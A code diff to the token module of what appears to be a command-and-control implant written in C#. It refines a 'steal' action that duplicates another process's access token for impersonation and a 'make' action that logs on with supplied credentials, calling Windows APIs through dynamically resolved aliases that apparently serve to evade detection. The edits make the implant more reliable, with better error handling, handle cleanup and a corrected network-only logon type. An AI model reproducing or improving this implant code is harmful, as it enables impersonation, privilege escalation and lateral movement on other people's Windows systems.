@@ -41,7 +41,19 @@ namespace Agent
                 return;
             }
 
-            switch(args["action"].ToLower())
+            if (!args.TryGetValue("action", out var action) || string.IsNullOrWhiteSpace(action))
+            {
+                messageManager.AddTaskResponse(new TaskResponse()
+                {
+                    user_output = "Failed: No action specified.",
+                    status = "error",
+                    completed = true,
+                    task_id = job.task.id,
+                }.ToJson());
+                return;
+            }
+
+            switch (action.ToLower())
             {
                 case "steal":
                     StealToken(job, args);
@@ -55,8 +67,8 @@ namespace Agent
                 default:
                     messageManager.AddTaskResponse(new TaskResponse()
                     {
-                        user_output = $"Failed: Invalid action specified.",
-                        status = "errored",
+                        user_output = "Failed: Invalid action specified.",
+                        status = "error",
                         completed = true,
                         task_id = job.task.id,
                     }.ToJson());
@@ -66,21 +78,44 @@ namespace Agent
         [System.Runtime.Versioning.SupportedOSPlatform("windows")]
         private void MakeToken(ServerJob job)
         {
-            CreateToken tokenOptions = JsonSerializer.Deserialize(job.task.parameters, CreateTokenJsonContext.Default.CreateToken);
-            if(tokenOptions is null){
-                return;
-            }
-            SafeAccessTokenHandle hToken = new SafeAccessTokenHandle();
+            CreateToken? tokenOptions;
             try
             {
-                //object[] logonParams = new object[] { tokenOptions.username, tokenOptions.domain, tokenOptions.password, logonType, Native.LogonProvider.LOGON32_PROVIDER_DEFAULT, hToken, IntPtr.Zero, IntPtr.Zero, IntPtr.Zero, IntPtr.Zero };
-                //bool result = Generic.InvokeFunc<bool>(luFunc, typeof(logonUsrDelegate), ref logonParams);
+                tokenOptions = JsonSerializer.Deserialize(job.task.parameters, CreateTokenJsonContext.Default.CreateToken);
+            }
+            catch (Exception e)
+            {
+                messageManager.AddTaskResponse(new TaskResponse()
+                {
+                    user_output = $"Failed to parse token options: {e.Message}",
+                    status = "error",
+                    completed = true,
+                    task_id = job.task.id,
+                }.ToJson());
+                return;
+            }
 
-                if(!Native.LogonUser(
+            if (tokenOptions is null)
+            {
+                messageManager.AddTaskResponse(new TaskResponse()
+                {
+                    user_output = "Failed: Invalid token options.",
+                    status = "error",
+                    completed = true,
+                    task_id = job.task.id,
+                }.ToJson());
+                return;
+            }
+
+            SafeAccessTokenHandle? hToken = null;
+            bool ownershipTransferred = false;
+            try
+            {
+                if (!Native.LogonUser(
                     tokenOptions.username,
                     tokenOptions.domain,
                     tokenOptions.password,
-                    tokenOptions.netOnly ? Native.LogonType.LOGON32_LOGON_NETWORK : Native.LogonType.LOGON32_LOGON_INTERACTIVE,
+                    tokenOptions.netOnly ? Native.LogonType.LOGON32_LOGON_NEW_CREDENTIALS : Native.LogonType.LOGON32_LOGON_INTERACTIVE,
                     Native.LogonProvider.LOGON32_PROVIDER_DEFAULT,
                     out hToken
                     ))
@@ -88,14 +123,16 @@ namespace Agent
                     messageManager.AddTaskResponse(new TaskResponse()
                     {
                         user_output = $"Failed: {Marshal.GetLastWin32Error()}",
+                        status = "error",
                         completed = true,
                         task_id = job.task.id,
                     }.ToJson());
                     return;
                 }
 
-                //hToken = (SafeAccessTokenHandle)logonParams[5];
-                messageManager.AddTaskResponse(this.tokenManager.AddToken(hToken, tokenOptions, job.task.id).ToJson());
+                var response = this.tokenManager.AddToken(hToken, tokenOptions, job.task.id);
+                ownershipTransferred = true;
+                messageManager.AddTaskResponse(response.ToJson());
                 return;
             }
             catch (Exception e)
@@ -103,108 +140,121 @@ namespace Agent
                 messageManager.AddTaskResponse(new TaskResponse()
                 {
                     user_output = $"Failed: {e}",
-                    status = "errored",
+                    status = "error",
                     completed = true,
                     task_id = job.task.id,
                 }.ToJson());
+            }
+            finally
+            {
+                if (!ownershipTransferred)
+                {
+                    hToken?.Dispose();
+                }
             }
         }
         [System.Runtime.Versioning.SupportedOSPlatform("windows")]
         private void StealToken(ServerJob job, Dictionary<string, string> args)
         {
-            if (!args.ContainsKey("pid"))
+            if (!args.TryGetValue("pid", out var pidStr) || string.IsNullOrWhiteSpace(pidStr))
             {
                 messageManager.AddTaskResponse(new TaskResponse()
                 {
-                    user_output = $"Failed: no pid specified.",
-                    status = "errored",
+                    user_output = "Failed: no pid specified.",
+                    status = "error",
                     completed = true,
                     task_id = job.task.id,
                 }.ToJson());
                 return;
             }
 
-            if (int.TryParse(args["pid"], out var pid))
+            if (!int.TryParse(pidStr, out var pid))
             {
-                try
+                messageManager.AddTaskResponse(new TaskResponse()
                 {
-                    Process proc = Process.GetProcessById(pid);
-                    SafeAccessTokenHandle hToken = new SafeAccessTokenHandle();
-                    SafeAccessTokenHandle dupHandle = new SafeAccessTokenHandle();
-                    
-                    SafeAccessTokenHandle procHandle = new SafeAccessTokenHandle(proc.Handle);
+                    user_output = $"Failed: invalid pid '{pidStr}'.",
+                    status = "error",
+                    completed = true,
+                    task_id = job.task.id,
+                }.ToJson());
+                return;
+            }
 
-                    object[] optParams = new object[] { procHandle.DangerousGetHandle(), (uint)TokenAccessLevels.MaximumAllowed, hToken};
+            SafeAccessTokenHandle? hToken = null;
+            SafeAccessTokenHandle? dupHandle = null;
+            bool dupOwnershipTransferred = false;
+            try
+            {
+                using var proc = Process.GetProcessById(pid);
+                hToken = new SafeAccessTokenHandle();
+                dupHandle = new SafeAccessTokenHandle();
 
-                    bool result = Generic.InvokeFunc<bool>(Resolver.GetFunc("opt"), typeof(openProcTokenDelegate), ref optParams);
+                object[] optParams = new object[] { proc.Handle, (uint)TokenAccessLevels.MaximumAllowed, hToken };
 
-                    if (!result)
-                    {
-                        messageManager.AddTaskResponse(new TaskResponse()
-                        {
-                            user_output = $"Failed: {Marshal.GetLastWin32Error()}",
-                            status = "errored",
-                            completed = true,
-                            task_id = job.task.id,
-                        }.ToJson());
-                        return;
-                    }
+                bool result = Generic.InvokeFunc<bool>(Resolver.GetFunc("opt"), typeof(openProcTokenDelegate), ref optParams);
+                hToken = (SafeAccessTokenHandle)optParams[2];
 
-                    hToken = (SafeAccessTokenHandle)optParams[2];
-                    object[] dtParams = new object[] { hToken.DangerousGetHandle(), (uint)TokenAccessLevels.MaximumAllowed, IntPtr.Zero, (uint)TokenImpersonationLevel.Impersonation, Native.TOKEN_TYPE.TokenImpersonation, dupHandle };
-
-                    result = Generic.InvokeFunc<bool>(Resolver.GetFunc("dte"), typeof(dupeTokenDelegate), ref dtParams);
-
-                    if (!result)
-                    {
-                        messageManager.AddTaskResponse(new TaskResponse()
-                        {
-                            user_output = $"Failed: {Marshal.GetLastWin32Error()}",
-                            status = "errored",
-                            completed = true,
-                            task_id = job.task.id,
-                        }.ToJson());
-                        return;
-                    }
-                    
-                    dupHandle = (SafeAccessTokenHandle)dtParams[5];
-
-                    if(dupHandle.IsInvalid)
-                    {
-                        messageManager.AddTaskResponse(new TaskResponse()
-                        {
-                            user_output = $"Failed: {Marshal.GetLastWin32Error()}",
-                            status = "errored",
-                            completed = true,
-                            task_id = job.task.id,
-                        }.ToJson());
-                        return;
-                    }
-
-
-                    CreateToken tokenOptions = new CreateToken();
-                    tokenOptions.name = $"Process {proc.Id} (Duplicated)";
-                    tokenOptions.username = proc.Id.ToString();
-                    tokenOptions.domain = "stolen";
-                    var response = this.tokenManager.AddToken(dupHandle, tokenOptions, job.task.id);
-
-                    response.tokens.First().process_id = proc.Id;
-
-                    messageManager.AddTaskResponse(response.ToJson());
-
-                    hToken.Dispose();
-                }
-                catch (Exception e)
+                if (!result || hToken.IsInvalid)
                 {
                     messageManager.AddTaskResponse(new TaskResponse()
                     {
-                        user_output = $"Failed: {e}",
-                        status = "errored",
+                        user_output = $"Failed: {Marshal.GetLastWin32Error()}",
+                        status = "error",
                         completed = true,
                         task_id = job.task.id,
                     }.ToJson());
+                    return;
                 }
-            
+
+                object[] dtParams = new object[] { hToken.DangerousGetHandle(), (uint)TokenAccessLevels.MaximumAllowed, IntPtr.Zero, (uint)TokenImpersonationLevel.Impersonation, Native.TOKEN_TYPE.TokenImpersonation, dupHandle };
+
+                result = Generic.InvokeFunc<bool>(Resolver.GetFunc("dte"), typeof(dupeTokenDelegate), ref dtParams);
+                dupHandle = (SafeAccessTokenHandle)dtParams[5];
+
+                if (!result || dupHandle.IsInvalid)
+                {
+                    messageManager.AddTaskResponse(new TaskResponse()
+                    {
+                        user_output = $"Failed: {Marshal.GetLastWin32Error()}",
+                        status = "error",
+                        completed = true,
+                        task_id = job.task.id,
+                    }.ToJson());
+                    return;
+                }
+
+                CreateToken tokenOptions = new CreateToken();
+                tokenOptions.name = $"Process {proc.Id} (Duplicated)";
+                tokenOptions.username = proc.Id.ToString();
+                tokenOptions.domain = "stolen";
+                var response = this.tokenManager.AddToken(dupHandle, tokenOptions, job.task.id);
+                dupOwnershipTransferred = true;
+
+                var addedToken = response.tokens?.FirstOrDefault();
+                if (addedToken is not null)
+                {
+                    addedToken.process_id = proc.Id;
+                }
+
+                messageManager.AddTaskResponse(response.ToJson());
+            }
+            catch (Exception e)
+            {
+                messageManager.AddTaskResponse(new TaskResponse()
+                {
+                    user_output = $"Failed: {e}",
+                    status = "error",
+                    completed = true,
+                    task_id = job.task.id,
+                }.ToJson());
+            }
+            finally
+            {
+                hToken?.Dispose();
+                if (!dupOwnershipTransferred)
+                {
+                    dupHandle?.Dispose();
+                }
             }
         }
     }
